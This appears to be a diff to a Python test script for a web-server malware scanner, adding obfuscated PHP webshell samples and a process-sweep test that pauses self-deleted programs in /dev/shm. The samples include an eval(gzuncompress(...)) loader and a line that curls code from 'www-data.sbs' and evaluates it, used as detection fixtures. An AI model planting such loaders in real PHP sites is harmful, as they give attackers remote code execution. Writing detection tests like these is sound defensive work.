@@ -37,11 +37,13 @@ spec.loader.exec_module(mon)
 php = os.environ.get('PHP_BIN') or shutil.which('php') or os.path.join(REPO, 'php', 'php.exe')
 
 samples = [
-    b"<?php\n$kaXb='ex'.'it';$GjSb='st'.'r'.'_repla'.'ce';$zipq='su'.'bstr';$gyDa='gzuncompr'.'ess';$MUCd='file_'.'get'.'_content'.'s';eval($gyDa($GjSb('xnrkhlcgif','>',$GjSb('zcmxwubhjv','<',$zipq($MUCd( __FILE__ ),-10442)))));$kaXb(0);\n?>\n\x00\x9c\xff tail",
+    b"<?php\n$kaXb='ex'.'it';$GjSb='st'.'r'.'_repla'.'ce';$zipq='su'.'bstr';$gyDa='gzuncompr'.'ess';$MUCd='file_'.'get'.'_content'.'s';eval($gyDa($GjSb('xnrkhlcgif','>',$GjSb('zcmxwubhjv','<',$zipq($MUCd( __FILE__ ),-10442)))));$kaXb(0);\n?>\n" + b"\x00\x9c\xff" * 200,
     b'<?php goto PNbTf; Dj3gG: $JDEHm .= "\\67\\x34\\x37"; goto G2QCX; CADRF: $JDEHm .= "\\141\\x32"; $\xe9t\xe9 = 1;',
     b"<?php\n// comment with 'quote\n$a = \"esc \\\" aped\" . 'x\\'y' . 12345;\n  \t$b\t=\r\n 7;",
     b"no php at all, just ?> and text",
     bytes(range(256)) * 4,
+    b'<?php\n$p = "' + b'A' * 300000 + b'";\neval(gzinflate($p)); echo 1;\n',
+    b'<?php echo 1; ?>\n<html>text after a close tag</html>\n<?php $x = \'y\'; ?>',
 ]
 for i, s in enumerate(samples):
     src = os.path.join(tmp, 's%d.bin' % i)
@@ -60,7 +62,7 @@ for i, s in enumerate(samples):
 
 # Matching from a learned file, as the scanner writes it.
 shell = samples[0]
-renamed = shell.replace(b'$kaXb', b'$ZzZz').replace(b'$GjSb', b'$Q1').replace(b'tail', b'other payload')
+renamed = shell.replace(b'$kaXb', b'$ZzZz').replace(b'$GjSb', b'$Q1').replace(b'\x00\x9c\xff', b'\x01\x9d\xfe')
 loader = b"<?php $h = 'www-data.sbs'; $c = curl_exec($x); EvaL(\"?>\" . $c);"
 rows = [
     {'kind': 'exact', 'value': hashlib.sha256(shell).hexdigest(), 'from': 'X.webshell'},
@@ -86,6 +88,31 @@ ok(mon.heuristic('/home/a/public_html/x.php', loader) == ('remote_code_loader', 
    'monitor: the remote loader rule fires')
 ok(mon.interesting('/home/a/public_html/s.com/wp-content/im789b2a/b03'),
    'monitor: extensionless files in the random folders are opened')
+
+# The sweep never pauses a customer's own ~/.local program, and does pause a
+# self-deleted one in /dev/shm.
+import sqlite3
+conn = sqlite3.connect(':memory:')
+conn.row_factory = sqlite3.Row
+conn.execute('CREATE TABLE settings(key TEXT PRIMARY KEY, value TEXT, updated_at INTEGER)')
+conn.execute('CREATE TABLE security_events(type TEXT, severity TEXT, description TEXT)')
+conn.execute("INSERT INTO settings(key,value) VALUES('auto_quarantine','1')")
+root = tempfile.mkdtemp()
+for pid, target in (('101', '/home/alice/.local/bin/tool (deleted)'), ('102', '/dev/shm/ibus-daemon (deleted)'),
+                    ('103', '/usr/bin/php')):
+    os.makedirs(os.path.join(root, 'proc', pid))
+    os.symlink(target, os.path.join(root, 'proc', pid, 'exe'))
+os.makedirs(os.path.join(root, 'proc', 'self'))
+open(os.path.join(root, 'proc', 'self', 'mounts'), 'w').write('proc /proc proc rw 0 0\n')
+paused = []
+mon.os.kill = lambda pid, sig: paused.append(pid)
+mon._last_sweep = 0
+found = {(k, w): (p, d) for k, w, p, d in mon.system_sweep(conn, now=10**9, root=root)}
+ok(found.get(('proc_from_home_local_deleted', '/home/alice/.local/bin/tool (deleted)')) == (None, False),
+   'sweep: a deleted program in ~/.local is reported, not paused')
+ok(found.get(('proc_from_tmp', '/dev/shm/ibus-daemon (deleted)')) == (102, True), 'sweep: a deleted program in /dev/shm is found')
+ok(paused == [102], 'sweep: only the /dev/shm one is paused')
+ok(not any(w == '/usr/bin/php' for _, w in found), 'sweep: an ordinary program is left alone')
 
 shutil.rmtree(tmp, ignore_errors=True)
 print('%d failure(s)' % fails)
